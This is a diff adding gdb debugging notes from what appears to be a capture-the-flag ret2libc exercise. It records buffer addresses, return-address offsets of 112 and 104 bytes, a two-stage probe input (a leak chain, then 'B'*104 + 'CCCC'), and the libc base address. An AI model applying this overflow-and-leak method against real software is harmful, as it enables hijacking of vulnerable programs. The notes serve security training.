@@ -1,0 +1,23 @@
+[gdb: stage-1 breakpoint right before call gets@plt]
+Breakpoint 1 at 0x804868a: file ret2libcGOT.c, line 27.
+Breakpoint 1, 0x0804868a in main () at ret2libcGOT.c:27
+eax (buf)   = 0xffffd26c
+esp         = 0xffffd250
+ebp         = 0xffffd2d8
+offset (ebp+4-buf) = 0x70 = 112
+
+[gdb: same breakpoint on the SECOND visit (main re-entered via ret)]
+probe stdin: line1 = leak chain (112), line2 = 'B'*104 + 'CCCC'
+probe written
+Breakpoint 1 at 0x804868a: file ret2libcGOT.c, line 27.
+Breakpoint 1, 0x0804868a in main () at ret2libcGOT.c:27
+1st visit: eax(buf)=0xffffd26c ebp=0xffffd2d8 offset=112
+Breakpoint 1, 0x0804868a in main () at ret2libcGOT.c:27
+2nd visit: eax(buf)=0xffffd27c ebp=0xffffd2e0 offset=104
+
+[banner strings]
+0x8048740:	"No surprise anymore, system disappeard QQ."
+0x804876b:	"Can you find it !?"
+
+[libc base under gdb (ASLR disabled by gdb)]
+	0xf7d80000 0xf7da3000    0x23000        0x0  r--p   /usr/lib/i386-linux-gnu/libc.so.6
